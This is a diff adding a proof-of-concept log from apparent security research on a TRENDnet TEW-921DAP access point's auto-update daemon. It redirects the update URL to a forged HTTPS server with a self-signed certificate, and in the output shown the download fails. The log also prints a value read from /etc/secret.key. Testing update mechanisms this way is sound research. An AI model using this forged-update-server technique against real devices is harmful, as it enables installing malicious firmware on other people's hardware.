@@ -1,0 +1,36 @@
+@@POC-BEGIN
+ 03:02:04 up 1 min,  0 users,  load average: 2.03, 0.54, 0.18
+Linux TEW-921DAP 5.10.221 #0 SMP Mon Jul 15 22:25:54 2024 aarch64 GNU/Linux
+board_name=unknown model=linux,dummy-virt
+fw_hwid=921-IPQ6000-AP-200728-00 fw_version=2.17 fw_version_build=2.17B02
+autofw: enable=1 interval=3600 upgrade_fw_cmd=sysupgrade
+autofw default info_url=https://www.trendnet.com/autofw/TEW-921DAP/V1/firmware-info.txt
+autofw daemon running? -> 
+/proc/mtd -> dev:    size   erasesize  name;
+/etc/secret.key -> bellwether
+(mode_autofw: sysupgrade --test steps [1]-[6] were recorded in the first boot)
+
+===== [7] autofw: forged update server (HTTPS, self-signed certificate) =====
+/var/state before: drwxrwxrwx    2 root     root            60 Jun 17 03:01 /var/state
+ls: /tmp/autofw: No such file or directory
+info_url now: https://192.168.10.2:18443/autofw/TEW-921DAP/V1/firmware-info.txt
+-- control: vendor GNU wget WITH certificate validation against the same server:
+Segmentation fault
+wget (validating) exit=139
+-- 7a. autofw remote check  (same command 'autofw start' runs every interval):
+sed: /var/state/autofw: No such file or directory
+remote_check: download https://192.168.10.2:18443/autofw/TEW-921DAP/V1/firmware-info.txt failed!, error code 4
+autofw remote check exit=255 (lines: 2)
+-- forged info file as downloaded by the device:
+-- autofw remote info:
+FW Filename: 
+FW Version: 
+FW Date: 
+FW MD5: 
+FW Size: 
+FW URL: 
+ReleaseNote URL: 
+Last Check Failed Time: 83 (00:00:00 ago)
+-- 7b. autofw remote get_fw start (download of the 'new firmware'):
+get_fw_start: get fw failed!, autofw.remote.fw_url is empty
+exit=255
